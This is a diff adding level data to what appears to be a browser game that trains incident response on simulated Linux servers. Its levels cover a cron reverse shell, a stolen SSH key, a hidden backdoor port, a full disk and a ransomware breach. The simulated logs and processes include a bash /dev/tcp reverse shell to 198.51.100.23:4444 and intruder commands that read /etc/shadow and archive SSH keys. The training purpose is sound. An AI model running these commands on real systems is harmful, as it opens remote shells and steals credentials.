+ cron:g=>{if(g.min%5!==0||!cronAny(g,/dev\/tcp/))return;emit(g,'cron',`CRON[${ri(g.r,7000,7999)}]`,"(root) CMD (/bin/bash -c 'bash -i >& /dev/tcp/198.51.100.23/4444 0>&1')",'/var/log/syslog');
+  if(!alive(g,/dev\/tcp/)){spawn(g,{ppid:1,u:'root',cpu:0.2,mem:0.1,tty:'?',cmd:'bash -c bash -i >& /dev/tcp/198.51.100.23/4444 0>&1',nohup:1},{l:'10.0.0.1:5'+ri(g.r,1000,9999),r:'198.51.100.23:4444',prog:'bash'});emit(g,'respawn','kernel','new outbound connection 10.0.0.1 -> 198.51.100.23:4444 (a root shell, started by cron)')}},
+ script:[[0.5,'chat','soc-bot','ALERT gw01: successful SSH login for "backup" (this account never logs in)'],[50,'chat','soc-bot','gw01: outbound connection to an unknown host on port 4444']],
+ amb:[(g,r)=>['auth',`sshd[${ri(r,3000,3999)}]`,`Failed password for invalid user ${pk(r,['admin','test','oracle','pi','ubuntu','git'])} from 203.0.113.${ri(r,2,250)} port ${ri(r,30000,65000)} ssh2`,'/var/log/auth.log'],
+  (g,r)=>intr8(g)?['intruder','auditd',`${g.procs.some(p=>p.u==='backup')?'backup':'root'} ran: ${pk(r,['ls -la /var/log','cat /etc/shadow','ps aux','tar czf /tmp/.k.tgz /etc/ssh','find / -name "*.pem"','who'])}`,'/var/log/audit.log']:null,
+  (g,r)=>['net','kernel',`[UFW BLOCK] IN=eth0 SRC=203.0.113.${ri(r,2,250)} DST=10.0.0.1 PROTO=TCP DPT=${pk(r,[23,3389,5900,8080])}`,'/var/log/syslog'],
+  (g,r)=>['auth',`sshd[${ri(r,3000,3999)}]`,`Disconnected from invalid user ${pk(r,['admin','test','pi'])} 203.0.113.${ri(r,2,250)} port ${ri(r,30000,65000)} [preauth]`,'/var/log/auth.log']],
+ sol:['grep Accepted /var/log/auth.log','submit 198.51.100.23','ls -l /etc/cron.d','rm /etc/cron.d/sysupdate','netstat -tnp',g=>'kill '+g.procs.filter(p=>p.u==='backup'&&/^sshd/.test(p.cmd)||/dev\/tcp/.test(p.cmd)).map(p=>p.pid).join(' ')]},
+
+{id:'keys',n:'Borrowed key',host:'git01',user:'root',cwd:'/root',clock:'03:20:00',tag:'auth.log · ssh-keygen · sed',ip:'10.0.1.4',
+ story:'At 03:12 someone logged in to the git server as the deploy bot from an address nobody knows, and they are copying repositories right now. Find whose SSH key was used, remove only that key, and kick them off.',
+ lesson:'sshd logs the fingerprint of the key used, and ssh-keygen -lf maps fingerprints back to keys. Revoke the key first, or they simply reconnect.',
+ users:{deploy:[1100],alice:[1101],bob:[1102],carol:[1103]},
+ procs:[[3101,612,'deploy',0.2,0.1,'?','sshd: deploy@notty',{st:'03:12'}],[3102,3101,'deploy',38,2.4,'?',"git-upload-pack '/srv/git/payments.git'",{st:'03:12'}]],
+ net:[{l:'10.0.1.4:22',r:'192.0.2.77:51122',pid:3101,prog:'sshd: deploy'}],
+ fs:()=>{const r=prng(909),A=[];let t=secs('01:00:00');const L=m=>A.push(sl('git01',t,`sshd[${ri(r,1000,2999)}]`,m));
+  for(let i=0;i<16;i++){t+=ri(r,200,500);if(i===12){t=secs('03:12:40');L(`Accepted publickey for deploy from 192.0.2.77 port 51122 ssh2: ED25519 SHA256:${fp(kb('bob'))}`)}
+   else if(i%3===1)L(`Accepted publickey for alice from 10.0.0.${ri(r,20,40)} port ${ri(r,40000,60000)} ssh2: ED25519 SHA256:${fp(kb('alice'))}`);else L(`Accepted publickey for deploy from 10.0.0.30 port ${ri(r,40000,60000)} ssh2: ED25519 SHA256:${fp(kb('ci'))}`)}
+  return{'/home/deploy/.ssh/':['','deploy',0o700],[AK9]:[J([KEY9('ci')+' ci@runner',KEY9('alice')+' alice@workstation',KEY9('bob')+' bob@old-laptop',KEY9('carol')+' carol@mac']),'deploy',0o600],'/var/log/auth.log':[J(A),'syslog:adm',0o640],
+   '/home/bob/notes.txt':[J(['- lost my old laptop on the train in november :(','- new laptop: ask carol to help set up keys']),'bob',0o600],
+   '/srv/git/':['','deploy',0o755],'/srv/git/payments.git/HEAD':['ref: refs/heads/main','deploy'],'/srv/git/infra.git/HEAD':['ref: refs/heads/main','deploy'],'/srv/git/web.git/HEAD':['ref: refs/heads/main','deploy'],'/srv/git/secrets.git/HEAD':['ref: refs/heads/main','deploy'],
+   '/root/README':J(['git01: the deploy user is shared by the CI runner and three developers.','Each public key is one line in /home/deploy/.ssh/authorized_keys.','The comment at the end of each line says whose key it is.'])}},
+ goals:[{t:'Submit the name of the person whose key was used',a:['bob','bob@old-laptop'],wrong:{alice:'alice did log in tonight, but as herself, from the office network.',ci:'The CI runner logs in from 10.0.0.30 every few minutes. That is normal.','ci@runner':'The CI runner logs in from 10.0.0.30 every few minutes. That is normal.'},
+   h:['grep "Accepted publickey for deploy" /var/log/auth.log. Most come from the CI runner at 10.0.0.30. One does not.','sshd logs the SHA256 fingerprint of the key. ssh-keygen -lf /home/deploy/.ssh/authorized_keys prints the fingerprint of every key with its comment.','The 192.0.2.77 login matches bob@old-laptop. submit bob'],n:'Every key login is in /var/log/auth.log with a fingerprint. Who logged in at 03:12?'},
+  {t:'Remove only that key from deploy\'s authorized_keys',ok:g=>{const c=(g.fs[AK9]||{}).c||'';return!c.includes(kb('bob'))&&[kb('ci'),kb('alice'),kb('carol')].every(k=>c.includes(k))},h:['Each line of /home/deploy/.ssh/authorized_keys is one key. The comment at the end names its owner.','sed -i deletes matching lines in place. Make the pattern match only the stolen key.',"sed -i '/old-laptop/d' /home/deploy/.ssh/authorized_keys"],n:'Removing a line from authorized_keys revokes that key.'},
+  {t:'Kick the attacker off the server',ok:g=>!alive(g,/deploy@notty|git-upload-pack/),h:['ps aux | grep deploy shows their sshd session and the git-upload-pack sending a repository.','kill the PID of sshd: deploy@notty; its git-upload-pack ends with it. While the key still works they will reconnect.'],n:'They are still connected. ps aux and netstat -tnp show their session.'}],
+ par:[300,14],clues:[[/192\.0\.2\.77/,'192.0.2.77 is not one of ours.'],[/old-laptop/,'a key from an "old laptop" still works here.']],
+ meter:{n:'Repos copied',rate:.48,stop:g=>!alive(g,/git-upload-pack/),warn:['payments.git is done, infra.git next','infra.git is done, web.git next','they are starting on secrets.git'],fail:'They cloned every repository, secrets included.',ok:'The copying stopped.'},
+ on:{kill:(g,p)=>{if(/git-upload-pack/.test(p.cmd)){const s=g.procs.find(q=>q.pid===p.ppid);if(s)die(g,s,'HUP')}}},
+ tick:g=>{const on=alive(g,/deploy@notty/),key=((g.fs[AK9]||{}).c||'').includes(kb('bob'));
+  if(on||!key){g.fl.rc=0;return}if(!g.fl.rc){g.fl.rc=g.t+14;return}if(g.t<g.fl.rc)return;g.fl.rc=0;
+  const s=spawn(g,{ppid:612,u:'deploy',cpu:0.2,mem:0.1,tty:'?',cmd:'sshd: deploy@notty'},{l:'10.0.1.4:22',r:'192.0.2.77:'+ri(g.r,50000,60000),prog:'sshd: deploy'});
+  spawn(g,{ppid:s.pid,u:'deploy',cpu:38,mem:2.4,tty:'?',cmd:"git-upload-pack '/srv/git/"+pk(g.r,['infra','web','secrets'])+".git'"});
+  emit(g,'intruder',`sshd[${s.pid}]`,`Accepted publickey for deploy from 192.0.2.77 port ${ri(g.r,50000,60000)} ssh2: ED25519 SHA256:${fp(kb('bob'))}`,'/var/log/auth.log')},
+ script:[[0.5,'chat','sec-lead','git01: deploy logged in from 192.0.2.77, that is not us. whose key is that?'],[70,'chat','sec-lead','they are pulling one repo after another. hurry.']],
+ amb:[(g,r)=>alive(g,/git-upload-pack/)?['intruder',`git-upload-pack[${pidOf(g,/git-upload-pack/)}]`,`sending ${pk(r,['payments','infra','web','secrets'])}.git to deploy@192.0.2.77 (${ri(r,800,9000)} objects)`]:null,
+  (g,r)=>['auth',`sshd[${ri(r,4000,4999)}]`,`Accepted publickey for deploy from 10.0.0.30 port ${ri(r,40000,60000)} ssh2: ED25519 SHA256:${fp(kb('ci'))}`,'/var/log/auth.log'],
+  (g,r)=>['git','gitd',`${pk(r,['alice','carol','ci-runner'])} pushed ${ri(r,1,5)} commit(s) to ${pk(r,['web','infra'])}.git`],
+  (g,r)=>['net','monitor',`outbound traffic to 192.0.2.77: ${alive(g,/git-upload-pack/)?ri(r,12,40)+' MB/s':'none'}`]],
+ sol:['grep "Accepted publickey for deploy" /var/log/auth.log','ssh-keygen -lf /home/deploy/.ssh/authorized_keys','submit bob',"sed -i '/old-laptop/d' /home/deploy/.ssh/authorized_keys",'ps aux | grep deploy',g=>'kill '+pidOf(g,/deploy@notty/)]},
+
+{id:'port',n:'Strange port',host:'db01',user:'root',cwd:'/root',clock:'04:15:00',tag:'netstat -tulpn · systemctl',ip:'10.0.2.5',
+ story:'The database server answers on port 31337, which nobody opened on purpose, and someone outside is connected to it right now. Shut it down so it stays down, even after a reboot.',
+ lesson:'systemd restarts a service with Restart=always the moment you kill it. systemctl stop ends it, disable keeps it from starting at boot.',
+ users:{postgres:[113,'postgres','/var/lib/postgresql',1],redis:[114,'redis','/var/lib/redis',1]},
+ procs:[[900,1,'postgres',1.2,6.1,'?','/usr/lib/postgresql/16/bin/postgres -D /var/lib/postgresql/16/main',{svc:'postgresql'}],[950,1,'redis',0.4,1.1,'?','/usr/bin/redis-server 127.0.0.1:6379',{svc:'redis-server'}],[1337,1,'root',2.1,0.3,'?','/usr/local/sbin/.dbus-helper -l 31337',{svc:'dbus-helper',st:'Dec12'}]],
+ svcs:{postgresql:{d:'PostgreSQL RDBMS',pid:900},'redis-server':{d:'Advanced key-value store',pid:950},'dbus-helper':{d:'D-Bus helper',pid:1337,exe:'/usr/local/sbin/.dbus-helper'}},
+ net:[{l:'0.0.0.0:5432',r:'0.0.0.0:*',st:'LISTEN',pid:900,prog:'postgres',svc:'postgresql'},{l:'127.0.0.1:6379',r:'0.0.0.0:*',st:'LISTEN',pid:950,prog:'redis-server',svc:'redis-server'},{l:'0.0.0.0:31337',r:'0.0.0.0:*',st:'LISTEN',pid:1337,prog:'.dbus-helper',svc:'dbus-helper'},{l:'10.0.2.5:31337',r:'203.0.113.50:52010',pid:1337,prog:'.dbus-helper'}],
+ fs:()=>({'/usr/local/sbin/':'','/usr/local/sbin/.dbus-helper':['','root',0o755,{bin:1,sz:880412,d:'Dec 12 19:58'}],'/etc/systemd/system/dbus-helper.service':[J(['[Unit]','Description=D-Bus helper','After=network.target','','[Service]','ExecStart=/usr/local/sbin/.dbus-helper -l 31337','Restart=always','RestartSec=3','','[Install]','WantedBy=multi-user.target']),'root',0o644,{d:'Dec 12 19:58'}],
+  '/var/lib/postgresql/':['','postgres',0o755],'/var/lib/redis/':['','redis',0o750],'/root/notes.txt':J(['db01 should only listen on 22 (ssh) and 5432 (postgres).','redis listens on 127.0.0.1 only, which is fine.'])}),
+ goals:[{t:'Stop the program listening on port 31337',ok:g=>!alive(g,/dbus-helper/),h:['netstat -tulpn lists listening ports with the PID and program behind each.','.dbus-helper (pid 1337) listens on 31337. The dot at the start of its name hides it from a plain ls.','It is a systemd service with Restart=always, so killing it just restarts it. systemctl stop dbus-helper'],n:'Which program owns port 31337? netstat -tulpn shows listening ports with their PIDs.'},
+  {t:'Make sure it does not start again at boot',ok:g=>!g.svcs['dbus-helper'].en,h:['systemctl status dbus-helper says "enabled": it starts at every boot.','systemctl disable dbus-helper'],n:'Stopped is not the same as disabled.'},
+  {t:'Delete its program file',ok:g=>gone(g,'/usr/local/sbin/.dbus-helper'),h:['systemctl status dbus-helper and the unit file both show the full path.','rm /usr/local/sbin/.dbus-helper'],n:'The unit file in /etc/systemd/system says which program it runs.'}],
+ par:[240,12],clues:[[/Restart=always/,'Restart=always: systemd revives it whenever its process dies.']],
+ meter:{n:'Data leaving',rate:.55,stop:g=>!alive(g,/dbus-helper/),warn:['someone is reading the customer table','half the customer table is out','password hashes are next'],fail:'The whole customer database left through port 31337.',ok:'Port 31337 is silent.'},
+ on:{start:(g,nm,p)=>{if(nm==='dbus-helper')g.later.push([g.t+2.5,()=>{if(alive(g,p.pid)){g.net.push({p:'tcp',l:'10.0.2.5:31337',r:'203.0.113.50:'+ri(g.r,50000,60000),st:'ESTABLISHED',pid:p.pid,prog:'.dbus-helper'});emit(g,'intruder',`.dbus-helper[${p.pid}]`,'client 203.0.113.50 connected again')}}])}},
+ script:[[0.5,'chat','dba-kim','why is db01 sending traffic to the internet at 4am??'],[55,'chat','dba-kim','the firewall logs show port 31337. that is not ours']],
+ amb:[(g,r)=>alive(g,/dbus-helper/)?['intruder',`.dbus-helper[${pidOf(g,/dbus-helper/)}]`,`client 203.0.113.50 read ${ri(r,200,2400)} KB`]:null,
+  (g,r)=>['net','kernel',`[UFW AUDIT] IN=eth0 SRC=203.0.113.${ri(r,2,250)} DST=10.0.2.5 PROTO=TCP DPT=${pk(r,[31337,31337,22,3306])}`,'/var/log/syslog'],
+  (g,r)=>['db','postgres[900]',`connection authorized: user=app database=shop (from 10.0.2.${ri(r,10,30)})`,'/var/log/syslog'],
+  (g,r)=>['db','redis[950]',`${ri(r,1,40)} changes in 300 seconds. Saving...`]],
+ sol:['netstat -tulpn','systemctl status dbus-helper','systemctl stop dbus-helper','systemctl disable dbus-helper','rm /usr/local/sbin/.dbus-helper']},
+
+{id:'disk',n:'Disk full',host:'app03',user:'root',cwd:'/root',clock:'13:30:00',tag:'df · du · truncate · systemctl',
+ story:'Disk alarm on the app server: 97% full and climbing. At 100% the database stops accepting writes. Free up space, keep the app running, and stop whatever is filling the disk.',
+ lesson:'Deleting a file that a process still has open frees nothing until the process closes it. truncate -s 0 empties it in place.',
+ users:{app:[120,'app','/opt/app',1],postgres:[113,'postgres','/var/lib/postgresql',1],ops:[1001,'ops,sudo,adm']},
+ disk:[40*GiB,9.4*GiB],
+ procs:[[990,1,'postgres',2.1,6.4,'?','/usr/lib/postgresql/16/bin/postgres -D /var/lib/postgresql/16/main',{svc:'postgresql'}],[2140,1,'app',11.8,8.1,'?','/opt/app/bin/app --config /etc/app/app.conf',{svc:'app'}]],
+ svcs:{postgresql:{d:'PostgreSQL RDBMS',pid:990},app:{d:'Shop API server',pid:2140,exe:'/opt/app/bin/app'}},
+ fs:()=>({'/opt/app/':['','app',0o755],'/opt/app/bin/app':['','app',0o755,{bin:1,sz:31e6}],'/etc/app/app.conf':J(['port=8080','log_level=debug    # TEMP for ticket OPS-311, set back to info afterwards!','log_file=/var/log/app/debug.log']),
+  '/var/log/app/':['','app',0o755],[DBG]:[J(['2026-12-13 13:29:58.112 DEBUG cache miss key=user:88121','2026-12-13 13:29:58.113 DEBUG sql SELECT * FROM carts WHERE user_id=88121','2026-12-13 13:29:58.114 DEBUG cache set key=user:88121 ttl=60','(... about 300,000 lines like these every minute ...)']),'app',0o644,{sz:27.1*GiB}],
+  '/var/log/app/app.log':[J(['2026-12-13 13:00:01 INFO started','2026-12-13 13:29:40 WARN disk usage above 95%']),'app',0o644,{sz:118e6}],
+  '/var/log/syslog':['','syslog:adm',0o640,{sz:41e6}],'/var/lib/postgresql/':['','postgres',0o755],'/var/lib/postgresql/16/main/base.dat':['','postgres',0o600,{bin:1,sz:0.9*GiB}],
+  '/home/ops/db-backup-2026-11.tar.gz':['','ops',0o640,{bin:1,sz:1.2*GiB}],'/etc/logrotate.d/app':J(['/var/log/app/app.log {','    daily','    rotate 7','    compress','}','# note: debug.log is not rotated']),
+  '/root/notes.txt':J(['OPS-311 (last week): turned on debug logging on app03 to chase a cart bug.','TODO: turn it back off.'])}),
+ init:g=>{g.fl.lvl='debug';g.fl.held=0;g.fl.lf=DBG},
+ goals:[{t:'Get disk use below 80%',ok:g=>{const D=disk(g);return D.used/D.size<.8},h:['df -h shows how full each disk is. du -sh /var/log/* shows which folder is big.','/var/log/app/debug.log is 27G. rm frees nothing while the app still holds the file open; truncate empties it in place.','truncate -s 0 /var/log/app/debug.log'],n:'df -h says how full the disk is. du -sh /var/log/* says where the space went.'},
+  {t:'Keep the app running',ok:g=>alive(g,APPRE),h:['systemctl status app','systemctl start app'],n:'The shop needs the app process. systemctl status app shows whether it runs.'},
+  {t:'Turn debug logging off (the app reads its config at start)',ok:g=>g.fl.lvl==='info'&&alive(g,APPRE),h:['/etc/app/app.conf says log_level=debug. A program reads its config when it starts.',"sed -i 's/=debug/=info/' /etc/app/app.conf",'Then restart the app so it reads the change: systemctl restart app'],n:'Why does the log grow so fast? Look at /etc/app/app.conf.'}],
+ par:[300,14],clues:[[/log_level=debug/,'the app is logging at debug level.']],
+ meter:{n:'Disk full',calc:g=>{const D=disk(g);return(D.used/D.size-.9)*1000},stop:g=>{const D=disk(g);return D.used/D.size<.8},lab:g=>{const D=disk(g);return(D.used/D.size*100).toFixed(1)+'% used'},
+  warn:['95% used','97.5% used: PostgreSQL is warning about space','99% used: writes are starting to fail'],fail:'The disk hit 100%. PostgreSQL crashed and the shop is down.',ok:'Plenty of room again.'},
+ on:{rm:(g,p,n)=>{if(p===g.fl.lf&&alive(g,APPRE)){g.fl.held+=size(n);g.later.push([g.t+2,()=>{if(g.fl.held>0){const D=disk(g);emit(g,'disk','monitor',`/ is still ${(D.used/D.size*100).toFixed(1)}% full: app (pid ${pidOf(g,APPRE)}) still has the deleted ${bn(p)} open`)}}])}},
+  kill:(g,p)=>{if(APPRE.test(p.cmd)&&g.fl.held>0){emit(g,'disk','monitor',`${hum(g.fl.held)} freed: the deleted log was finally closed`);g.fl.held=0}},
+  start:(g,nm,p)=>{if(nm!=='app')return;const c=(g.fs['/etc/app/app.conf']||{c:''}).c;g.fl.lvl=/^\s*log_level\s*=\s*debug/m.test(c)?'debug':'info';const m=c.match(/^\s*log_file\s*=\s*(\S+)/m);g.fl.lf=m?norm(m[1]):DBG;
+   if(!g.fs[g.fl.lf]&&g.fs[par(g.fl.lf)])g.fs[g.fl.lf]={t:'f',o:'app',gr:'app',m:0o644,c:'',d:nowD(g)};emit(g,'svc',`app[${p.pid}]`,`started, log_level=${g.fl.lvl}`)}},
+ tick:(g,dt)=>{if(!alive(g,APPRE))return;const rate=g.fl.lvl==='debug'?9e6:15e3,n=g.fs[g.fl.lf];if(g.fl.held>0&&!n)g.fl.held+=rate*dt;else if(n)n.sz=size(n)+rate*dt},
+ script:[[0.5,'chat','oncall-bot','app03: disk / above 95%. at 100% postgres stops.'],[60,'chat','dev-omar','did anyone ever turn off that debug logging from OPS-311?']],
+ amb:[(g,r)=>alive(g,APPRE)&&g.fl.lvl==='debug'?['app',`app[${pidOf(g,APPRE)}]`,`DEBUG cache miss key=user:${ri(r,10000,99999)} (the debug log grows ~500 MB a minute)`]:null,
+  g=>{const D=disk(g);return['disk','monitor',`/ is ${(D.used/D.size*100).toFixed(1)}% full (${hum(D.size-D.used)} free)`]},
+  g=>{const p=disk(g);const f=p.used/p.size;return f>.985?['db','postgres[990]','WARNING: could not extend file "base/16384/2619": No space left on device','/var/log/syslog']:f>.95?['db','postgres[990]','LOG: checkpoint starting: low free space','/var/log/syslog']:['db','postgres[990]','LOG: checkpoint complete','/var/log/syslog']},
+  (g,r)=>['http','app-lb',`${ri(r,80,220)} requests/min, p95 ${alive(g,APPRE)?ri(r,90,180)+' ms':'DOWN (no backend)'}`]],
+ sol:['df -h','du -sh /var/log/*','du -sh /var/log/app/*','truncate -s 0 /var/log/app/debug.log',"sed -i 's/=debug/=info/' /etc/app/app.conf",'systemctl restart app']},
+
+{id:'breach',n:'Full breach',host:'prod-core',user:'ops',cwd:'/home/ops',clock:'05:55:00',tag:'everything · with sudo',ip:'10.0.0.20',
+ story:'The big one. Production has been taken over: something is encrypting the shared files, an attacker key sits in root\'s SSH account, and a cron job brings it all back. You have sudo. Stop the damage first, then clean up.',
+ lesson:'Contain first (stop the damage), then find the way in, then remove every foothold: keys, accounts and scheduled jobs.',
+ users:{ops:[1001,'ops,sudo,adm'],'svc-backup':[1004,'svc-backup,sudo'],sysadm:[0,'root','/root']},
+ procs:[[6066,1,'root',71.3,3.2,'?','/dev/shm/.k/kcryptd -r /srv/share',{nohup:1,st:'05:41',time:'9:47'}],[880,1,'www-data',1.1,2.3,'?','php-fpm: pool www']],
+ fs:()=>{const F=['q4-forecast.xlsx','payroll-2026.csv','contracts/acme-msa.pdf','contracts/globex-nda.pdf','board-minutes-nov.docx','roadmap-2027.pptx','customers.db','invoices/2026-11.pdf','invoices/2026-12.pdf','brand/logo.svg','brand/fonts.zip','hr/handbook.pdf','hr/reviews-2026.xlsx','eng/architecture.md','eng/oncall.md','eng/runbooks.tar','sales/pipeline.xlsx','sales/pricing.pdf','legal/patents.pdf','photos/offsite.zip'];
+  const o={'/srv/share/':['','root',0o775]};F.forEach((f,i)=>{const lk=i<2;o['/srv/share/'+f+(lk?'.locked':'')]=['','root:ops',0o664,{sz:30000+i*91137,bin:1,d:lk?'Dec 13 05:52':'Dec 11 16:20'}]});
+  o['/srv/share/README-LOCKED.txt']=[J(['YOUR FILES ARE ENCRYPTED.','Send 2 BTC to get them back. You have 24 hours.']),'root',0o644,{d:'Dec 13 05:41'}];
+  const r=prng(1212),A=[];let t=secs('05:10:00');const L=(s,m)=>A.push(sl('prod-core',t,s,m));
+  for(let i=0;i<30;i++){t+=ri(r,20,60);if(i===4)L(`sshd[${ri(r,900,1999)}]`,`Accepted publickey for ops from 10.0.0.8 port ${ri(r,50000,60000)} ssh2`);else if(i>=8)L(`sshd[${ri(r,900,1999)}]`,`Failed password for svc-backup from 203.0.113.99 port ${ri(r,30000,65000)} ssh2`);else L(`sshd[${ri(r,900,1999)}]`,`Failed password for invalid user ${pk(r,['admin','oracle','test'])} from 198.51.100.${ri(r,2,250)} port ${ri(r,30000,65000)} ssh2`)}
+  t=secs('05:37:02');L('sshd[2301]','Accepted password for svc-backup from 203.0.113.99 port 44190 ssh2');t+=40;L('sudo','svc-backup : TTY=pts/1 ; PWD=/tmp ; USER=root ; COMMAND=/usr/sbin/useradd -o -u 0 -g 0 -d /root sysadm');
+  t+=60;L('sudo','svc-backup : TTY=pts/1 ; PWD=/tmp ; USER=root ; COMMAND=/usr/bin/tee -a /root/.ssh/authorized_keys');t+=70;L('sudo','svc-backup : TTY=pts/1 ; PWD=/tmp ; USER=root ; COMMAND=/usr/bin/tee /etc/cron.d/0hourly-sync');
+  t+=40;L('sshd[2301]','Disconnected from user svc-backup 203.0.113.99 port 44190');
+  return Object.assign(o,{'/dev/shm/':['','root',0o1777],'/dev/shm/.k/':['','root',0o755,{d:'Dec 13 05:41'}],'/dev/shm/.k/kcryptd':['','root',0o755,{bin:1,sz:1310720,d:'Dec 13 05:41'}],
+   '/etc/cron.d/0hourly-sync':[J(['# sync job','*/2 * * * * root /dev/shm/.k/kcryptd -r /srv/share >/dev/null 2>&1']),'root',0o644,{d:'Dec 13 05:40'}],
+   '/etc/cron.d/e2scrub_all':['30 3 * * 0 root test -e /run/systemd/system || SERVICE_MODE=1 /usr/lib/x86_64-linux-gnu/e2fsprogs/e2scrub_all_cron','root',0o644,{d:'Oct 02 10:11'}],
+   '/root/.ssh/':['','root',0o700],[AK12]:[J([KEY9('opslap')+' ops@laptop','ssh-rsa AAAAB3NzaC1yc2EAAAADAQABAAABgQ'+fp('vps')+fp('vps2')+' root@vps-7731']),'root',0o600,{d:'Dec 13 05:39'}],
+   '/var/log/auth.log':[J(A),'syslog:adm',0o640],'/var/log/audit.log':['','root:adm',0o640],
+   '/home/ops/incident.txt':J(['INCIDENT 05:50: files in /srv/share are turning into .locked','Order of work:','  1) stop the encryption','  2) find out how they got in','  3) remove their access','  4) remove anything that restarts it','You have sudo on this box.'])})},
+ init:g=>{g.fl.lk=2;g.fl.et=0},
+ goals:[{t:'Stop the process that is encrypting /srv/share',ok:g=>!alive(g,/kcryptd/),h:['You are ops: ps aux shows root\'s processes, but only sudo can kill them. top shows the busiest process.','kcryptd (pid 6066) runs from /dev/shm, a folder that lives in RAM. Real kernel crypto threads have [brackets].','sudo kill -9 6066'],n:'Files are being encrypted right now. top shows what is busy.'},
+  {t:'Submit the IP address the attacker came in from',a:['203.0.113.99'],wrong:{'10.0.0.8':'10.0.0.8 is you, from the office.'},h:['grep Accepted /var/log/auth.log','svc-backup logged in by password from 203.0.113.99 after a run of failures.'],n:'auth.log records every successful login.'},
+  {t:'Remove the attacker\'s key from root\'s authorized_keys (keep ops@laptop)',ok:g=>{const c=(g.fs[AK12]||{}).c||'';return!c.includes('vps-7731')&&c.includes(kb('opslap'))},h:['/root/.ssh is root-only, so use sudo: sudo cat /root/.ssh/authorized_keys','One key is ops@laptop. The other, root@vps-7731, was added at 05:39.',"sudo sed -i '/vps-7731/d' /root/.ssh/authorized_keys"],n:'auth.log shows a sudo tee into root\'s authorized_keys. What did they add?'},
+  {t:'Remove the cron job that restarts the encryptor',ok:g=>!cronAny(g,/kcryptd/),h:['sudo ls -l /etc/cron.d: one file was created minutes ago.','sudo cat /etc/cron.d/0hourly-sync: it runs kcryptd every 2 minutes.','sudo rm /etc/cron.d/0hourly-sync'],n:'Kill it and it may come back. What is scheduled on this box?'}],
+ par:[420,20],clues:[[/203\.0\.113\.99/,'203.0.113.99 keeps showing up.'],[/root@vps-7731/,'root@vps-7731 is not one of ours.']],
+ meter:{n:'Files encrypted',calc:g=>g.fl.lk/20*100,stop:g=>!alive(g,/kcryptd/),lab:g=>`${g.fl.lk} / 20 files`,warn:['half the shared files are gone','15 of 20 files are locked','almost everything is encrypted'],fail:'Every file in /srv/share is encrypted.',ok:'The encryption stopped.'},
+ tick:(g,dt)=>{if(!alive(g,/kcryptd/))return;g.fl.et+=dt;if(g.fl.et<7.5)return;g.fl.et=0;const k=Object.keys(g.fs).sort().find(p=>p.startsWith('/srv/share/')&&g.fs[p].t==='f'&&!/\.locked$|README-LOCKED/.test(p));if(!k)return;
+  const n=g.fs[k];delete g.fs[k];g.fs[k+'.locked']=Object.assign({},n,{c:'',bin:1,sz:size(n)+16,d:nowD(g)});g.fl.lk++;emit(g,'intruder','auditd',`kcryptd[${pidOf(g,/kcryptd/)}] encrypted ${k} -> ${bn(k)}.locked`,'/var/log/audit.log')},
+ cron:g=>{if(g.min%2!==0||!cronAny(g,/kcryptd/))return;emit(g,'cron',`CRON[${ri(g.r,7000,7999)}]`,'(root) CMD (/dev/shm/.k/kcryptd -r /srv/share >/dev/null 2>&1)','/var/log/syslog');
+  if(!alive(g,/kcryptd/)&&!gone(g,'/dev/shm/.k/kcryptd')){const p=spawn(g,{ppid:1,u:'root',cpu:71.3,mem:3.2,tty:'?',cmd:'/dev/shm/.k/kcryptd -r /srv/share',nohup:1});emit(g,'respawn',`kcryptd[${p.pid}]`,'started by cron, encrypting again','/var/log/syslog')}},
+ script:[[0.5,'chat','cto','prod-core: files in /srv/share are turning into .locked. whatever you do, stop that first!'],[45,'chat','soc-bot','prod-core: a new uid-0 account "sysadm" was created at 05:38'],[100,'chat','cto','how many files are left?']],
+ amb:[(g,r)=>['auth',`sshd[${ri(r,3000,3999)}]`,`Failed password for svc-backup from 203.0.113.${pk(r,[99,99,14,201])} port ${ri(r,30000,65000)} ssh2`,'/var/log/auth.log'],
+  (g,r)=>alive(g,/kcryptd/)?['cpu','monitor',`kcryptd using ${ri(r,68,75)}% CPU, writing ${ri(r,40,90)} MB/s in /srv/share`]:['cpu','monitor',`CPU ${ri(r,4,12)}%, /srv/share is quiet`],
+  (g,r)=>['chat',pk(r,['finance-jo','hr-lee','sales-max']),alive(g,/kcryptd/)?pk(r,['my spreadsheet will not open!','everything in the share ends in .locked??','is the file share down?']):pk(r,['ok, no new .locked files on my side','is it safe to save again?'])],
+  (g,r)=>['net','kernel',`[UFW BLOCK] IN=eth0 SRC=203.0.113.${ri(r,2,250)} DST=10.0.0.20 PROTO=TCP DPT=${pk(r,[22,445,3389])}`,'/var/log/syslog']],
+ sol:['sudo top',g=>'sudo kill -9 '+pidOf(g,/kcryptd/),'sudo ls -l /etc/cron.d','sudo rm /etc/cron.d/0hourly-sync',g=>alive(g,/kcryptd/)?'sudo kill -9 '+pidOf(g,/kcryptd/):'ps aux | grep kcryptd','grep Accepted /var/log/auth.log','submit 203.0.113.99','sudo cat /root/.ssh/authorized_keys',"sudo sed -i '/vps-7731/d' /root/.ssh/authorized_keys"]}
+];
+
+/* ---------- saves ---------- */
+const newSave=()=>({v:1,lv:{},set:{},stats:{played:0,solved:0,fails:0,cmds:0,hints:0,stars:0,cleared:0}});
+const starsOf=(s,L)=>((s.lv[L.id]||{}).st)||0;
+const unlocked=(s,i)=>i===0||starsOf(s,LEVELS[i-1])>0;
+const totalStars=s=>LEVELS.reduce((a,L)=>a+starsOf(s,L),0);
+function fix(s){const d=newSave();if(!s||typeof s!=='object'||Array.isArray(s))return d;
+ if(!s.lv||typeof s.lv!=='object'||Array.isArray(s.lv))s.lv={};
+ for(const k of Object.keys(s.lv)){const r=s.lv[k];if(!r||typeof r!=='object'||Array.isArray(r)){delete s.lv[k];continue}r.st=[0,1,2,3].includes(r.st)?r.st:0;r.t=Number.isFinite(r.t)&&r.t>0?r.t:0;r.c=Number.isFinite(r.c)&&r.c>0?r.c:0}
+ if(!s.set||typeof s.set!=='object'||Array.isArray(s.set))s.set={};delete s.set.snd;
+ if(!s.stats||typeof s.stats!=='object'||Array.isArray(s.stats))s.stats={};for(const k in d.stats){const v=s.stats[k];s.stats[k]=Number.isFinite(v)&&v>=0?v:0}
+ s.stats.stars=totalStars(s);s.stats.cleared=LEVELS.filter(L=>starsOf(s,L)>0).length;s.v=1;return s}
+return{LEVELS,KEY,MIN,CLK,newGame,tick,run,complete,touch,prompt,meterLabel,newSave,fix,starsOf,unlocked,totalStars,disk,alive,pidOf,hum,fmtT,NAMES,MAN}})();
+if(typeof module!=='undefined')module.exports=RA;
+</script>
+
+<script>
+(()=>{
